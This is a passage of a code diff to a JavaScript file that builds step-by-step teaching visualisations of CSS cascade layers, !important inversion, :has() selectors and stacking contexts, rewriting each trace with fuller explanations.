             { value: "normal", label: "Normal Rules: Later Layer Beats Higher Specificity" },
             { value: "important", label: "!important Rules: EARLIER Layer Wins (Inversion!)" },
         ],
         build(opt = "normal") {
-            const order = ["@layer reset", "@layer vendor", "@layer components", "@layer utilities", "Unlayered CSS"];
+            const order = ["reset", "vendor", "components", "utilities", "unlayered"];
+            const ladder = (marks, tags = {}) => namedRow("low -> high", order, marks, tags);
+            const panes = (a, b) =>
+                panesHTML([
+                    { title: a[0], items: [{ text: a[1], cls: a[2] }] },
+                    { title: b[0], items: [{ text: b[1], cls: b[2] }] },
+                ]);
+            const step = (a, b, note) => ({ stage: stackHTML(a, b), note });
             if (opt === "important") {
+                const inv = (marks, tags = {}) => namedRow("!important: strong -> weak", order, marks, tags);
                 return trace([
-                    {
-                        stage: cellsHTML(order, { 0: "is-active", 3: "is-active" }, { 0: "!important", 3: "!important" }),
-                        note: "Scenario: Both <code>@layer reset</code> (earliest) and <code>@layer utilities</code> (later) declare <code>!important</code> on <code>display</code>.",
-                    },
-                    {
-                        stage: rowHTML("Spec Inversion Rule", [{ t: "!important INVERTS layer precedence (just like User !important > Author !important)!", c: "is-cmp" }]),
-                        note: "Why? So foundational safety/a11y guards in early layers (<code>[hidden] { display: none !important }</code>) cannot be broken accidentally!",
-                    },
-                    {
-                        stage: cellsHTML(order, { 0: "is-done", 1: "is-dim", 2: "is-dim", 3: "is-out", 4: "is-out" }, { 0: "HIGHEST !imp", 3: "loses", 4: "LOWEST !imp" }),
-                        note: "Under <code>!important</code>, <code>@layer reset !important</code> beats <code>@layer utilities !important</code> AND unlayered <code>!important</code>!",
-                    },
-                    {
-                        stage: rowHTML("takeaway", [{ t: "Keep !important out of utilities; reserve early-layer !important for [hidden] guards", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Normal styles climb UP the layer list (<code>utilities</code> > <code>reset</code>); <code>!important</code> styles invert and climb DOWN (<code>reset !important</code> > <code>utilities !important</code>).",
-                    },
+                    step(ladder({}), panes(["@layer reset", "[hidden] { display: none }", "is-act"], ["@layer utilities", ".flex { display: flex }", "is-act"]), "One element has both the <code>hidden</code> attribute and the class <code>flex</code>. The two rules set <code>display</code> in different layers."),
+                    step(ladder({ 0: "is-out", 3: "is-done" }, { 3: "wins" }), panes(["@layer reset", "display: none loses", "is-out"], ["@layer utilities", "display: flex wins", "is-done"]), "With normal declarations the later layer wins. The element that should be hidden is shown, although it has <code>hidden</code>."),
+                    step(ladder({ 0: "is-active" }, { 0: "+ !important" }), panes(["@layer reset", "display: none !important", "is-act"], ["@layer utilities", ".flex { display: flex }", "is-out"]), "Add <code>!important</code> to the guard. Every <code>!important</code> declaration beats every normal one, so the element is hidden."),
+                    step(ladder({ 0: "is-active", 3: "is-active" }, { 0: "!important", 3: "!important" }), panes(["@layer reset", "display: none !important", "is-act"], ["@layer utilities", "display: flex !important", "is-act"]), "Now a utility also says <code>!important</code>. Two important declarations compete, and the layers must decide again."),
+                    step(inv({ 0: "is-done", 3: "is-out" }, { 0: "wins", 3: "loses" }), panes(["@layer reset", "display: none !important", "is-done"], ["@layer utilities", "display: flex !important", "is-out"]), "For <code>!important</code> the layer order is <b>reversed</b>: the earliest layer wins. <code>reset</code> beats <code>utilities</code>, so the element stays hidden."),
+                    step(inv({ 0: "is-done", 1: "is-cmp", 2: "is-cmp", 3: "is-cmp", 4: "is-out" }, { 0: "strongest", 4: "weakest" }), flagRow("full ranking", [{ t: "reset > vendor > components > utilities > unlayered", c: "is-cmp" }]), "Unlayered CSS flips too. Among <code>!important</code> rules it is the weakest, although it is the strongest among normal rules."),
+                    step(inv({ 0: "is-done" }), flagRow("why", [{ t: "an early layer can protect a rule for good", c: "is-done" }]), "The reason: a base layer can lock a safety rule such as <code>[hidden]</code> that later code cannot break by accident. Browsers reverse user and author styles the same way."),
+                    step(inv({ 0: "is-done", 3: "is-out" }), flagRow("takeaway", [{ t: "!important only for guards in early layers", c: "is-done" }]), "<b>Conclusion.</b> Normal rules climb the layer list: later wins. <code>!important</code> rules go the other way: earlier wins. Keep <code>!important</code> out of utilities."),
                 ]);
             }
+            const vendor = "#dp-root table.dp-grid td.dp-cell.is-today";
             return trace([
-                {
-                    stage: cellsHTML(order, { 0: "is-dim", 1: "is-active", 2: "is-dim", 3: "is-active", 4: "is-cmp" }, { 1: "(1, 3, 2)", 3: "(0, 1, 0)", 4: "watch out!" }),
-                    note: "Line 1 contract: <code>@layer reset, vendor, components, utilities;</code>. Notice <b>Unlayered CSS</b> sits ABOVE all named layers!",
-                },
-                {
-                    stage: panesHTML([
-                        { title: "@layer vendor (priority 2)", items: [{ text: "#dp table.grid td.today -> specificity (1, 3, 2)", cls: "is-out" }] },
-                        { title: "@layer utilities (priority 4)", items: [{ text: ".bg-brand -> specificity (0, 1, 0) WINS!", cls: "is-done" }] },
-                    ]),
-                    note: "Cascade compares <b>Layer Precedence BEFORE Specificity</b>: <code>utilities (0, 1, 0)</code> beats <code>vendor (1, 3, 2)</code> effortlessly!",
-                },
-                {
-                    stage: rowHTML("Unlayered Trap Check", [{ t: "Wrap reset.css inside @layer reset — unlayered p { margin:0 } would beat @layer utilities!", c: "is-cmp" }]),
-                    note: "If a legacy reset stylesheet is left outside <code>@layer</code>, its unlayered rules overpower every normal layered utility!",
-                },
-                {
-                    stage: rowHTML("Donut @scope Bonus", [{ t: "@scope (.prose) to (.demo-stage) -> stops prose bleed + breaks ties by DOM proximity", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Declare your full <code>@layer</code> stack on line 1, import third-party CSS into <code>layer(vendor)</code>, and keep zero accidental unlayered resets.",
-                },
+                step(ladder({}), flagRow("line 1", [{ t: "@layer reset, vendor, components, utilities;", c: "is-act" }]), "The first line fixes the order of the layers. The position in this list is the priority; unlayered CSS sits above all of them."),
+                step(ladder({ 1: "is-active" }, { 1: "(1,3,2)" }), panes(["@layer vendor", vendor + " (1,3,2)", "is-act"], ["@layer utilities", "no rule yet", ""]), "A vendor stylesheet styles today's cell with a long ID selector of specificity <code>(1, 3, 2)</code>."),
+                step(ladder({ 1: "is-active", 3: "is-active" }, { 1: "(1,3,2)", 3: "(0,1,0)" }), panes(["@layer vendor", "background: #ff0055", "is-act"], ["@layer utilities", ".bg-brand { background: teal } (0,1,0)", "is-act"]), "Your utility class <code>.bg-brand</code> matches the same cell with only <code>(0, 1, 0)</code>."),
+                step(ladder({ 1: "is-out", 3: "is-done" }, { 3: "wins" }), panes(["@layer vendor", "loses: lower layer", "is-out"], ["@layer utilities", "teal wins", "is-done"]), "The cascade compares <b>layers before specificity</b>. <code>utilities</code> is later than <code>vendor</code>, so <code>(0, 1, 0)</code> beats <code>(1, 3, 2)</code>."),
+                step(ladder({ 3: "is-active" }), panes(["@layer utilities", ".bg-brand (0,1,0)", "is-out"], ["@layer utilities", ".card .bg-muted (0,2,0) wins", "is-done"]), "Specificity still matters <b>inside</b> one layer: two utilities are compared in the usual way, then by source order."),
+                step(ladder({ 3: "is-out", 4: "is-done" }, { 4: "wins" }), panes(["@layer utilities", ".bg-brand", "is-out"], ["no @layer", "td { background: white } (0,0,1)", "is-done"]), "A legacy rule outside every layer beats all of them, even with a weak selector like <code>td</code>. This is the usual surprise."),
+                step(ladder({ 0: "is-active", 3: "is-done", 4: "is-dim" }), panes(["@layer reset", "td { background: white }", "is-out"], ["@layer utilities", ".bg-brand wins again", "is-done"]), "Fix: put the legacy rule into <code>@layer reset</code>. It is now the lowest layer and the utility wins again."),
+                step(ladder({ 1: "is-active" }), flagRow("third party", [{ t: '@import url("vendor.css") layer(vendor);', c: "is-act" }]), "You do not have to edit third-party files: <code>@import ... layer(vendor)</code> places the whole file into that layer."),
+                step(ladder({ 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done" }), flagRow("result", [{ t: "layer decides first, specificity second", c: "is-done" }]), "<b>Conclusion.</b> Declare the layer order on line 1 and keep every stylesheet in a layer. Then priority comes from the architecture, not from longer selectors."),
             ]);
         },
     };
 
     VIZ["q23-layer-architecture"] = {
         title: "Taming Third-Party Vendor Specificity (1, 3, 2) With @layer",
-        legend: [["lg-out", "vendor ID wins / !important debt"], ["lg-done", "(0,1,0) component wins cleanly"]],
+        legend: [["lg-act", "current step"], ["lg-out", "vendor ID wins / !important debt"], ["lg-done", "(0,1,0) class wins cleanly"]],
         options: [
             { value: "layered", label: "Optimal: @layer reset, vendor, components, utilities" },
             { value: "unlayered", label: "Baseline: Flat Unlayered CSS Clash" },
         ],
         build(opt = "layered") {
+            const vendor = "#dp-root table.dp-grid td.dp-cell.is-today";
+            const step = (vText, vCls, oText, oCls, cell, cellCls, note, titles = ["vendor rule", "our override"]) => ({
+                stage: stackHTML(
+                    panesHTML([
+                        { title: titles[0], items: [{ text: vText, cls: vCls }] },
+                        { title: titles[1], items: [{ text: oText, cls: oCls }] },
+                    ]),
+                    flagRow("today cell", [{ t: cell, c: cellCls }])
+                ),
+                note,
+            });
+            const red = "background: #ff0055";
+            const teal = "background: #2dd4bf";
             if (opt === "unlayered") {
                 return trace([
-                    {
-                        stage: rowHTML("Vendor Rule", [{ t: "#dp-root table.dp-grid td.dp-cell.is-today { background: #ff0055 } -> (1, 3, 2)", c: "is-act" }]),
-                        note: "Third-party calendar ships an ID-rooted descendant chain with specificity <code>(1, 3, 2)</code>.",
-                    },
-                    {
-                        stage: rowHTML("Design System Class", [{ t: ".dp-today-brand { background: #2dd4bf } -> (0, 1, 0) LOSES!", c: "is-out" }]),
-                        note: "In flat unlayered CSS, your clean single-class override loses regardless of file import order.",
-                    },
-                    {
-                        stage: rowHTML("Ugly Workaround", [{ t: "#dp-root .dp-today-brand { background: #2dd4bf !important }", c: "is-out" }]),
-                        note: "Team couples code to vendor internal IDs and escalates to <code>!important</code>.",
-                    },
-                    {
-                        stage: rowHTML("verdict", [{ t: "Specificity shouldn't dictate architectural ownership across vendor boundaries", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> Without <code>@layer</code>, third-party selector bloat pollutes your own stylesheet specificity.",
-                    },
+                    step(vendor, "is-act", "none yet", "", red, "is-cmp", "The third-party calendar paints today's cell with <code>" + vendor + "</code>. All CSS here is unlayered."),
+                    step(vendor, "is-act", ".dp-today-brand", "is-act", red, "is-cmp", "The design system adds one class, <code>.dp-today-brand</code>, with a teal background. The cell matches both rules."),
+                    step("(1, 3, 2)", "is-done", "(0, 1, 0)", "is-out", red, "is-out", "Specificity is compared column by column. The vendor has <code>1</code> ID and we have <code>0</code>, so the first column already decides."),
+                    step("(1, 3, 2) loaded first", "is-done", "(0, 1, 0) loaded last", "is-out", red, "is-out", "Loading our file last does not help. Source order only counts when specificity is equal."),
+                    step("(1, 3, 2)", "is-done", "#dp-root .dp-today-brand (1, 1, 0)", "is-out", red, "is-out", "Copying the vendor ID is not enough either: the IDs now tie at <code>1</code>, but <code>1</code> class is less than <code>3</code>."),
+                    step(red, "is-out", teal + " !important", "is-done", teal, "is-done", "The team gives up and adds <code>!important</code>. The cell turns teal."),
+                    step("hover, selected, disabled ...", "is-cmp", "each needs !important too", "is-out", "styles fight again", "is-out", "Every later state now has to beat an <code>!important</code> rule, so it also needs <code>!important</code>. The problem spreads."),
+                    step("vendor renames #dp-root", "is-out", "our selector no longer matches", "is-out", "update breaks the style", "is-out", "The override is tied to the vendor's internal ID. A library update can break it without any change in your code."),
+                    step("specificity decides", "is-out", "who owns the style? unclear", "is-out", "debt", "is-out", "<b>Conclusion.</b> In flat CSS the longest selector wins, not the code that should own the style. Cascade layers remove that fight."),
                 ]);
             }
+            const t = ["@layer vendor", "@layer components"];
             return trace([
-                {
-                    stage: rowHTML("1. Layer Order Header", [{ t: "@layer reset, vendor, components, utilities;", c: "is-act" }]),
-                    note: "Step 1: Lock global architectural layer precedence at the top of your entry stylesheet.",
-                },
-                {
-                    stage: rowHTML("2. Sandbox Vendor CSS", [{ t: "@import url('datepicker.css') layer(vendor); -> traps (1, 3, 2) inside vendor!", c: "is-done" }]),
-                    note: "Step 2: Pulling third-party CSS into <code>layer(vendor)</code> isolates all its IDs inside priority tier 2.",
-                },
-                {
-                    stage: rowHTML("3. Clean Override", [{ t: "@layer components { .dp-today-brand { background: #2dd4bf } } -> (0, 1, 0) WINS!", c: "is-done" }]),
-                    note: "Step 3: Because <code>components &gt; vendor</code>, specificity <code>(0, 1, 0)</code> wins without even looking at <code>(1, 3, 2)</code>!",
-                },
-                {
-                    stage: rowHTML("Verified", [{ t: "Computed background = #2dd4bf (0 IDs, 0 !important)", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> <code>@layer</code> separates architectural ownership from selector complexity.",
-                },
+                step("not loaded yet", "", "not written yet", "", "no style", "is-cmp", "The entry stylesheet starts with <code>@layer reset, vendor, components, utilities;</code>. This line fixes the order before any rule exists.", t),
+                step('@import url("datepicker.css") layer(vendor);', "is-act", "not written yet", "", red, "is-cmp", "The third-party file is imported into <code>layer(vendor)</code>. Its file does not need any edit.", t),
+                step(vendor + " (1, 3, 2)", "is-act", "not written yet", "", red, "is-cmp", "Its strong ID selector still works as before, but only inside the <code>vendor</code> layer.", t),
+                step("(1, 3, 2)", "is-act", ".dp-today-brand (0, 1, 0)", "is-act", "two rules match", "is-act", "Our override goes into <code>@layer components</code> as a single class. Both rules set <code>background</code> on the same cell.", t),
+                step("layer 2 of 4", "is-out", "layer 3 of 4", "is-done", teal, "is-done", "The cascade checks the layer first. <code>components</code> comes after <code>vendor</code>, so it wins and specificity is never compared.", t),
+                step("file order changed", "is-cmp", "still in the later layer", "is-done", teal, "is-done", "The order of the rules in the files no longer matters. The list on line 1 decides.", t),
+                step("vendor adds :hover rules", "is-cmp", "one class is still enough", "is-done", teal, "is-done", "A library update with even stronger selectors stays inside <code>vendor</code> and cannot take over your class.", t),
+                step("no ID copied", "is-done", "no !important", "is-done", teal, "is-done", "Check the result in DevTools: the computed background is <code>#2dd4bf</code>, and the vendor declaration is crossed out.", t),
+                step("third-party code: low layer", "is-done", "your code: higher layer", "is-done", "teal, no hacks", "is-done", "<b>Conclusion.</b> Put third-party CSS into an early layer and your own CSS into a later one. A <code>(0, 1, 0)</code> class then beats <code>(1, 3, 2)</code>.", t),
             ]);
         },
     };
 
     VIZ["t24-has-relational"] = {
         title: "Relational :has() Queries & Pre-Filtered :nth-child(even of :not([hidden]))",
-        legend: [["lg-done", "matched & adapted"], ["lg-out", "filtered hidden row"], ["lg-act", "querying subtree"]],
+        legend: [["lg-done", "matched & adapted"], ["lg-out", "hidden / not matched"], ["lg-act", "querying"]],
         build() {
+            const step = (selector, stage, note) => ({ stage: stackHTML(flagRow("selector", [{ t: selector, c: "is-act" }]), stage), note });
+            const card = (kids, state, sub) =>
+                layoutStageSVG(760, 126, ".card", [
+                    { x: 40, y: 44, w: 320, h: 56, label: kids, state: "n-act" },
+                    { x: 400, y: 44, w: 320, h: 56, label: sub, state },
+                ]);
+            const rows = (marks, tags) => namedRow("rows", ["r1", "r2", "r3", "r4", "r5"], marks, tags);
             return trace([
-                {
-                    stage: layoutStageSVG(760, 126, "1. Parent Structural Query: .card:has(> figure) Upgrades 1-Col -> 2-Col Split!", [
-                        { x: 40, y: 36, w: 320, h: 66, label: ".card (no figure -> 1-col block)", state: "n-idle" },
-                        { x: 390, y: 36, w: 120, h: 66, label: "<figure>", state: "n-act" },
-                        { x: 518, y: 36, w: 202, h: 66, label: ".card:has(> figure) -> 2-col!", state: "n-done" },
-                    ]),
-                    note: "<code>.card:has(&gt; figure)</code> inspects direct children and switches layout to a 2-column Grid with zero prop-drilled modifier classes.",
-                },
-                {
-                    stage: rowHTML("2. Previous-Sibling Query", [{ t: "h2:has(+ .eyebrow-sub) { margin-block-end: 0.25rem }", c: "is-done" }]),
-                    note: "<code>h2:has(+ .eyebrow-sub)</code> selects <code>&lt;h2&gt;</code> right <em>before</em> a subtitle — previously impossible in CSS!",
-                },
-                {
-                    stage: cellsHTML(
-                        ["r1 (vis #1)", "r2 [hidden]", "r3 (vis #2 -> STRIPED!)", "r4 (vis #3)", "r5 (vis #4 -> STRIPED!)"],
-                        { 0: "is-dim", 1: "is-out", 2: "is-done", 3: "is-dim", 4: "is-done" },
-                        { 1: "skipped", 2: "even #2", 4: "even #4" }
-                    ),
-                    note: "<code>tr:nth-child(even of :not([hidden]))</code> filters out <code>[hidden]</code> Row 2 first, keeping zebra stripes alternating on visible rows <code>r3</code> and <code>r5</code>!",
-                },
-                {
-                    stage: rowHTML("3. Parent State Query", [{ t: ".form-row:has(input:user-invalid) -> highlights wrapper & label in 0 JS!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Anchor <code>:has(&gt; ...)</code> to component classes and use <code>:nth-child(An+B of selector)</code> for filter-resilient lists.",
-                },
+                step(".card .title", card("classic CSS looks down", "n-idle", "parent cannot react"), "Classic selectors point downward or to later siblings. A parent could not change because of what is inside it."),
+                step(".card:has(> figure)", card("children: h2, p", "n-idle", "no figure: 1 column"), "<code>:has()</code> looks inside the card. There is no direct <code>&lt;figure&gt;</code> child, so the rule does not match."),
+                step(".card:has(> figure)", card("children: figure, div", "n-done", "matches: 2 columns"), "A card with a <code>&lt;figure&gt;</code> child matches and switches to a two-column grid. No modifier class is needed."),
+                step("h2:has(+ .eyebrow-sub)", namedRow("siblings", ["h2", "p.eyebrow-sub"], { 0: "is-done", 1: "is-active" }, { 0: "selected", 1: "found after it" }), "With <code>+</code> the query looks at the next sibling. The <code>h2</code> before a subtitle gets a smaller bottom margin."),
+                step(".form-row:has(input:user-invalid)", namedRow("row", [".form-row", "label", "input"], { 0: "is-done", 1: "is-done", 2: "is-out" }, { 2: ":user-invalid" }), "A state of a child can style the parent: the label of an invalid input turns red, with no JavaScript."),
+                step("tr:nth-child(even)", rows({ 1: "is-out", 3: "is-done" }, { 1: "hidden", 3: "striped" }), "Zebra stripes by DOM position: rows 2 and 4 are even. Row 2 is <code>hidden</code>, so visible <code>r1</code> and <code>r3</code> sit together with the same colour."),
+                step("tr:nth-child(even of :not([hidden]))", rows({ 1: "is-out" }, { 0: "#1", 2: "#2", 3: "#3", 4: "#4" }), "The <code>of</code> part filters first. The hidden row is skipped and the visible rows are numbered 1 to 4."),
+                step("tr:nth-child(even of :not([hidden]))", rows({ 1: "is-out", 2: "is-done", 4: "is-done" }, { 2: "#2 striped", 4: "#4 striped" }), "<code>even</code> now means visible numbers 2 and 4, which are <code>r3</code> and <code>r5</code>. The stripes alternate again."),
+                step(".card:has(> figure)  ->  (0, 1, 1)", namedRow("specificity", [".card (0,1,0)", "figure (0,0,1)"], { 0: "is-cmp", 1: "is-cmp" }), "<code>:has()</code> adds the specificity of its strongest argument: <code>(0, 1, 0)</code> for the class plus <code>(0, 0, 1)</code> for <code>figure</code>."),
+                step("parent, sibling, state, filtered count", namedRow("used", [":has(>)", ":has(+)", ":has(:user-invalid)", "nth-child(of)"], { 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done" }), "<b>Conclusion.</b> <code>:has()</code> lets an element react to its children, siblings and states, and <code>:nth-child(... of S)</code> counts only the elements you care about."),
             ]);
         },
     };
 
     VIZ["q24-has-adaptive-card"] = {
         title: "Self-Adapting Card & Form Field: Prop-Drilling vs :has() Queries",
-        legend: [["lg-out", "extra classes / broken stripes"], ["lg-done", "zero-class :has() adaptation"]],
+        legend: [["lg-act", "current step"], ["lg-out", "wrong layout / extra work"], ["lg-done", "zero-class :has() adaptation"]],
         options: [
             { value: "has", label: "Optimal: :has(> figure) + :has(+ .sub) + :has(:user-invalid)" },
             { value: "props", label: "Baseline: Manual Modifier Classes & JS Listeners" },
         ],
         build(opt = "has") {
+            const card = (label, a, aState, b, bState) =>
+                layoutStageSVG(760, 126, label, [
+                    { x: 40, y: 44, w: 200, h: 56, label: a, state: aState },
+                    { x: 256, y: 44, w: 464, h: 56, label: b, state: bState },
+                ]);
+            const one = (label, text, state) => layoutStageSVG(760, 126, label, [{ x: 40, y: 44, w: 680, h: 56, label: text, state }]);
+            const step = (stage, chip, c, note) => ({ stage: stackHTML(stage, flagRow("css / code", [{ t: chip, c }])), note });
             if (opt === "props") {
                 return trace([
-                    {
-                        stage: rowHTML("Template Burden", [{ t: "Must pass .card--has-figure & .h2--has-sub flags through 4 component layers", c: "is-out" }]),
-                        note: "Every caller must synchronize boolean layout classes with optional children.",
-                    },
-                    {
-                        stage: rowHTML("CMS Slot Mismatch", [{ t: "Optional <figure> returns empty -> card stuck in 2-col with 200px blank hole!", c: "is-out" }]),
-                        note: "If an image slot renders empty while <code>.card--has-figure</code> stays true, a <code>200px</code> empty column remains.",
-                    },
-                    {
-                        stage: rowHTML("JS Invalid Sync", [{ t: "Requires blur/input/invalid JS listeners just to color parent <label> red", c: "is-out" }]),
-                        note: "Parent form-field highlighting required imperative DOM class toggling.",
-                    },
-                    {
-                        stage: rowHTML("verdict", [{ t: "Duplicated truth between DOM structure and modifier class strings", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> Let CSS query actual child presence directly instead of duplicating state in class strings.",
-                    },
+                    step(card("Card with image", "figure", "n-idle", "title and text", "n-idle"), ".feature-card--has-figure", "is-act", "The layout depends on a modifier class. Whoever renders the card must add <code>.feature-card--has-figure</code> when there is an image."),
+                    step(one("A flag travels down", "page -> list -> wrapper -> card: hasFigure", "n-cmp"), "4 layers pass one boolean", "is-cmp", "The flag has to be passed through every component layer. A second flag, <code>.h2--has-sub</code>, does the same for the subtitle."),
+                    step(card("Markup and class agree", "figure", "n-done", "title and text", "n-done"), "class present, figure present", "is-done", "While the data is complete, the two copies of the truth agree and the card looks right."),
+                    step(card("The CMS returns no image", "text block", "n-out", "empty column", "n-out"), "class present, figure missing", "is-out", "The image is empty but the flag is still true. The text is squeezed into the <code>200px</code> column and the wide column stays empty."),
+                    step(one("The opposite mistake", "figure without the class: stacked, not side by side", "n-out"), "class forgotten", "is-out", "Another caller sends a figure but forgets the class. The image and the text stack instead of forming two columns."),
+                    step(one("Form field errors", "input invalid, label still grey", "n-idle"), "CSS cannot reach the label from the input", "is-cmp", "Without <code>:has()</code>, an invalid input cannot style its own row or the label before it."),
+                    step(one("So JavaScript mirrors the state", "blur, input, invalid listeners toggle a class", "n-act"), "row.classList.toggle(\"is-error\", ...)", "is-act", "Script listens to several events only to copy the input state onto the parent. A missed event leaves a red label on a valid field."),
+                    step(one("Two sources of truth", "DOM content and class names can differ", "n-out"), "keep them in sync by hand", "is-out", "<b>Conclusion.</b> Modifier classes repeat what the DOM already says, and they go wrong when the copies differ. Let CSS read the DOM with <code>:has()</code>."),
                 ]);
             }
             return trace([
-                {
-                    stage: rowHTML("1. Media Presence", [{ t: ".feature-card:has(> figure) -> 200px minmax(0, 1fr) ONLY when <figure> exists", c: "is-done" }]),
-                    note: "Step 1: Omitting <code>&lt;figure&gt;</code> automatically collapses the card back to a full-width single column.",
-                },
-                {
-                    stage: rowHTML("2. Heading + Subtitle", [{ t: ".feature-card h2:has(+ .eyebrow-sub) -> tightens margin from 16px to 4px", c: "is-done" }]),
-                    note: "Step 2: <code>&lt;h2&gt;</code> tightens spacing only when an adjacent <code>.eyebrow-sub</code> actually follows it.",
-                },
-                {
-                    stage: rowHTML("3. Validation Escalation", [{ t: ".form-row:has(input:user-invalid) label { color: #f48771 }", c: "is-done" }]),
-                    note: "Step 3: Parent label and border react live to descendant <code>:user-invalid</code> state with zero JavaScript.",
-                },
-                {
-                    stage: rowHTML("Result", [{ t: "0 prop-drilled modifier classes + 0 JS state listeners", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Scoped direct-child and sibling <code>:has()</code> queries keep HTML templates lean and self-healing.",
-                },
+                step(one("Plain card", "title and text in one column", "n-idle"), ".feature-card { display: grid }", "is-act", "The card starts as a simple one-column grid. The HTML has no modifier class at all."),
+                step(card("The card has a figure", "figure", "n-act", "title and text", "n-done"), ".feature-card:has(> figure)", "is-done", "The rule matches because a direct <code>&lt;figure&gt;</code> child exists. The columns become <code>200px minmax(0, 1fr)</code>."),
+                step(one("The CMS returns no image", "one full-width column", "n-done"), ":has(> figure) no longer matches", "is-done", "Without the <code>&lt;figure&gt;</code> the rule stops matching by itself. No empty column is possible."),
+                step(one("Heading alone", "h2 margin below: 1rem", "n-idle"), ".feature-card h2 { margin-block: 0 1rem }", "is-act", "A heading with no subtitle keeps the normal space below it."),
+                step(one("Heading with subtitle", "h2 margin below: 0.25rem", "n-done"), "h2:has(+ .eyebrow-sub)", "is-done", "When <code>.eyebrow-sub</code> follows directly, the heading selects itself and moves closer to it."),
+                step(one("Form row, untouched", "label: normal colour", "n-idle"), "pattern + required", "is-act", "The cluster field is empty on load. <code>:user-invalid</code> does not match yet, so nothing is red."),
+                step(one("User types a capital and leaves", "label: red", "n-out"), ".form-row:has(input:user-invalid) label", "is-act", "The value breaks the pattern. The input matches <code>:user-invalid</code>, so the row matches too and its label turns red."),
+                step(one("User fixes the value", "label: normal again", "n-done"), "rule stops matching", "is-done", "After a valid value the selector no longer matches. No listener had to remove a class."),
+                step(one("Result", "0 modifier classes, 0 state listeners", "n-done"), ":has(>)  :has(+)  :has(:user-invalid)", "is-done", "<b>Conclusion.</b> The DOM is the only source of truth: <code>:has()</code> reads children, siblings and input state, so the styles cannot get out of sync."),
             ]);
         },
     };
 
     VIZ["t25-stacking-contexts"] = {
         title: "Why z-index: 99999 Loses to z-index: 1 Across Sibling Stacking Contexts",
-        legend: [["lg-out", "trapped inside z=0 folder"], ["lg-done", "paints on top (z=1 folder)"], ["lg-act", "comparing root context"]],
+        legend: [["lg-out", "trapped / covered"], ["lg-done", "paints on top"], ["lg-act", "being compared"]],
         build() {
             const W = 800, H = 220;
             const nodes = {
-                root: { x: 290, y: 12, w: 220, h: 38, label: "Root <html> Context" },
-                cardA: { x: 60, y: 86, w: 290, h: 44, label: ".card-a (transform: translateY(0))", sub: "Creates Stacking Context [0]!" },
-                tip: { x: 85, y: 164, w: 240, h: 40, label: ".tooltip (z-index: 99999)", sub: "Path = [0, 99999]" },
-                cardB: { x: 450, y: 86, w: 290, h: 44, label: ".card-b (position:relative; z-index:1)", sub: "Path = [1] -> PAINTS OVER .tooltip!" },
+                root: { x: 290, y: 12, w: 220, h: 38, label: "root <html> context" },
+                cardA: { x: 60, y: 86, w: 290, h: 44, label: ".card-a" },
+                tip: { x: 85, y: 164, w: 240, h: 40, label: ".tooltip z: 99999" },
+                cardB: { x: 450, y: 86, w: 290, h: 44, label: ".card-b z: 1" },
             };
             const edges = [{ a: "root", b: "cardA" }, { a: "cardA", b: "tip" }, { a: "root", b: "cardB" }];
+            const g = (n, sub, e = {}, label = {}) => scene(W, H, nodes, edges, { n, sub, e, label });
             return trace([
-                {
-                    stage: scene(W, H, nodes, edges, { n: { root: "n-act", cardA: "n-act" }, e: { "root>cardA": "e-act" } }),
-                    note: "Step 1: <code>.card-a</code> has a residual <code>transform: translateY(0)</code> (or <code>opacity: 0.99</code>), silently creating a Stacking Context at level <code>0</code>!",
-                },
-                {
-                    stage: scene(W, H, nodes, edges, { n: { root: "n-done", cardA: "n-out", tip: "n-out" }, e: { "cardA>tip": "e-act" } }),
-                    note: "Step 2: <code>.tooltip</code> sets <code>z-index: 99999</code>, which ONLY orders it inside <code>.card-a</code> (flattened to <code>[0, 99999]</code> before leaving <code>.card-a</code>!).",
-                },
-                {
-                    stage: scene(W, H, nodes, edges, { n: { root: "n-done", cardA: "n-out", tip: "n-out", cardB: "n-done" }, e: { "root>cardB": "e-done" } }),
-                    note: "Step 3: At the root context, <code>.card-b</code> (<code>[1]</code>) compares against <code>.card-a</code> (<code>[0]</code>): <code>1 &gt; 0</code>, so <code>.card-b</code> covers <code>.tooltip</code>!",
-                },
-                {
-                    stage: rowHTML("2 Clean Escapes", [
-                        { t: "1. Remove the lingering transform (drop animation-fill-mode: forwards)", c: "is-done" },
-                        { t: "2. Or promote overlay to Top Layer ([popover] / <dialog>)", c: "is-done" },
-                    ]),
-                    note: "<b>Conclusion.</b> <code>z-index</code> never escapes its parent Stacking Context; audit unexpected <code>transform</code>/<code>opacity</code> ancestors or use Top Layer.",
-                },
+                { stage: g({}, { tip: "a child of .card-a" }), note: "Two sibling cards. <code>.card-a</code> contains a tooltip with <code>z-index: 99999</code>, and <code>.card-b</code> has <code>position: relative; z-index: 1</code>." },
+                { stage: g({ cardA: "n-act" }, { cardA: "transform: translateY(0)" }, { "root>cardA": "e-act" }), note: "<code>.card-a</code> still has <code>transform: translateY(0)</code> from an animation. It moves nothing, but it creates a new <b>stacking context</b>." },
+                { stage: g({ cardA: "n-cmp", tip: "n-act" }, { tip: "99999 counts only inside .card-a" }, { "cardA>tip": "e-act" }), note: "The tooltip's <code>99999</code> orders it only against other things inside <code>.card-a</code>. There it is on top." },
+                { stage: g({ cardA: "n-act", tip: "n-cmp", cardB: "n-act" }, { cardA: "level 0 in root", cardB: "level 1 in root" }, { "root>cardA": "e-act", "root>cardB": "e-act" }), note: "In the root context only the two cards are compared. <code>.card-a</code> takes part as one flat layer at level <code>0</code>, <code>.card-b</code> at level <code>1</code>." },
+                { stage: g({ cardA: "n-out", tip: "n-out", cardB: "n-done" }, { cardB: "paints over the tooltip" }, { "root>cardB": "e-done" }), note: "<code>1 &gt; 0</code>, so <code>.card-b</code> is painted above the whole of <code>.card-a</code>, tooltip included." },
+                { stage: g({ cardA: "n-out", tip: "n-out", cardB: "n-done" }, { tip: "still covered" }, {}, { tip: ".tooltip z: 999999999" }), note: "Raising the tooltip to <code>999999999</code> changes nothing. The number never leaves <code>.card-a</code>." },
